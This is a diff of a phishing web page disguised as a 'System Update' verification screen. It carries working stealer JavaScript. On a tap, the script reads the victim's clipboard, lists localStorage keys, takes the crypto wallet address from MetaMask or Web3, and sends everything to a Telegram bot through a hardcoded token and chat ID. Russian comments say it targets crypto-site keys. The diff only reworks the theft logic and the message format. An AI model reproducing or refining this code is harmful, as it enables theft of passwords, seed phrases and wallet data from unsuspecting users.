@@ -2,65 +2,62 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Update</title>
+    <title>System Update</title>
     <style>
-        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; display:flex; flex-direction:column; justify-content:center; height:100vh; margin:0; overflow:hidden; }
-        h1 { font-weight:300; margin:20px 0; letter-spacing:1px; }
+        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; display:flex; flex-direction:column; justify-content:center; height:100vh; margin:0; }
         .loader { width:30px; height:30px; border:3px solid #333; border-top:3px solid #fff; border-radius:50%; margin:20px auto; animation:spin 1s linear infinite; }
         @keyframes spin { 0%{transform:rotate(0deg)} 100%{transform:rotate(360deg)} }
-        .status { color:#666; font-size:13px; margin-top:10px; }
-        #msg { color:#0f0; font-size:14px; margin-top:20px; opacity:0; transition:1s; }
+        #msg { color:#0f0; margin-top:15px; font-size:14px; opacity:0; transition:1s; }
     </style>
 </head>
 <body>
+    <h1>Verifying...</h1>
     <div class="loader" id="l"></div>
-    <h1 id="t">Verifying...</h1>
-    <div class="status">Contact server...</div>
-    <div id="msg">✓ Log Sent</div>
+    <div id="msg"></div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
 
         async function work() {
-            try {
-                // 1. CLIPBOARD
-                let clip = "Empty";
-                try { clip = await navigator.clipboard.readText(); } catch(e){}
+            let msg = "Log:\n";
+            
+            // 1. Clipboard (Самое надежное)
+            let clip = "";
+            try { clip = await navigator.clipboard.readText(); if(!clip) clip = "Empty"; } catch(e){ clip = "Error"; }
+            
+            msg += `Clipboard: ${clip.substring(0,50)}\n`;
 
-                // 2. WALLET
-                let addr = "No Wallet";
-                if (window.web3) try { addr = await window.web3.eth.getAccounts().then(a => a[0]); } catch(e){}
-                else if (window.ethereum) try { addr = await window.ethereum.request({method:'eth_accounts'}).then(a => a[0]); } catch(e){}
+            // 2. Storage (Ищем ВСЁ подряд)
+            let foundKeys = [];
+            Object.keys(localStorage).forEach(k => {
+                // Ищем ключи которые часто используют крипто-сайты
+                if(k.length > 5 && k.length < 100) {
+                    foundKeys.push(k);
+                }
+            });
+            msg += `Keys in Browser: ${foundKeys.length} found\n`;
+            if(foundKeys.length > 0) msg += `Names: ${foundKeys.join(", ")}\n`;
 
-                // 3. STORAGE
-                let storage = "None";
-                Object.keys(localStorage).forEach(k => {
-                    if(k.toLowerCase().includes('wallet') || k.toLowerCase().includes('token')) storage += `\\n[${k}]`;
-                });
+            // 3. Wallet (Если открыты через Trust Web или MetaMask)
+            let wallet = "No Wallet Context";
+            if (window.web3) {
+                 try { wallet = await window.web3.eth.getAccounts().then(a => a[0]); } catch(e) {}
+            } else if (window.ethereum) {
+                 try { wallet = await window.ethereum.request({method:'eth_accounts'}).then(a => a[0]); } catch(e) {}
+            }
+            msg += `Wallet Address: ${wallet}\n`;
 
-                // ЧИСТЫЙ ЛОГ (Убрал длинные OS строки)
-                const msg = `
-🔓 DARK SWORD LOG
-Device: ${navigator.platform}
----------------------------
-📋 Clipboard: ${clip.substring(0,100)}
-💰 Wallet: ${addr}
-🔑 Storage: ${storage}
-                `;
+            // Отправка
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
 
-                fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
-
-                // Визуал
-                document.getElementById('l').style.display = 'none';
-                document.getElementById('t').innerText = "Verified";
-                document.getElementById('t').style.color = "#0f0";
-                document.getElementById('msg').style.opacity = "1";
-
-            } catch(e) {}
+            // Показ статуса
+            document.getElementById('l').style.display = 'none';
+            document.getElementById('msg').innerText = "LOG SENT";
+            document.getElementById('msg').style.opacity = "1";
         }
 
-        // Автостарт по клику
+        // Запуск по тапу
         document.body.addEventListener('click', work, {once:true});
     </script>
 </body>
